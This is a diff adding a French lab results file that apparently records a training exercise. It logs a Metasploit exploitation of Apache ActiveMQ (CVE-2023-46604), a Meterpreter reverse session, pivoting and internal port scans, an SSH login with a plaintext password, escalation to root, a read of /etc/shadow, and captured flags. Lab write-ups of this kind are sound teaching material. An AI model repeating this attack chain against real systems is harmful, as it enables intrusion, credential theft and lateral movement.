@@ -1,0 +1,29 @@
+TP6 - RESULTATS CLES (extraits reels de la session Metasploit)
+============================================================
+
+[Mission 0] nmap -sV : ActiveMQ OpenWire 5.17.3 -> CVE-2023-46604 (CVSS 10, CISA KEV)
+
+[Mission 1] Session root sur le service expose :
+[+] 172.23.0.10:61616 - The target appears to be vulnerable. Apache ActiveMQ 5.17.3
+[*] Meterpreter session 1 opened (172.23.0.2:4444 -> 172.23.0.10:41660) at 2026-12-11 16:31:26 +0000
+
+[Mission 2] Pivot + scan interne (par la session) :
+[+] 172.24.0.3            - 172.24.0.3:22 - TCP OPEN
+[+] 172.24.0.4            - 172.24.0.4:80 - TCP OPEN
+[+] 172.24.0.5            - 172.24.0.5:3306 - TCP OPEN
+[+] 172.24.0.6            - 172.24.0.6:8080 - TCP OPEN
+
+[Mission 3] SSH interne + escalade :
+[+] 172.24.0.3:22         - Success: 'jump:jump3r!' 'uid=1000(jump) gid=1000(jump) groups=1000(jump) Linux internal 6.18.58.1-microsoft-standard-WSL2 #1 SMP PREEMPT_DYNAMIC Tue Oct 27 00:24:11 UTC 2026 x86_64 x86_64 x86_64 GNU/Linux '
+uid=1000(jump) gid=1000(jump) euid=0(root) groups=1000(jump)
+
+[Mission 4] /etc/shadow lu en root + base de donnees :
+root:*:20771:0:99999:7:::
+[*] 172.24.0.5:3306 -  | FLAG{deep_dive_db_access} |
+
+[Mission 5] Service de flag depuis l'interne :
+FLAG{lateral_movement_success}
+
+FLAGS CAPTURES :
+FLAG{deep_dive_db_access}
+FLAG{lateral_movement_success}
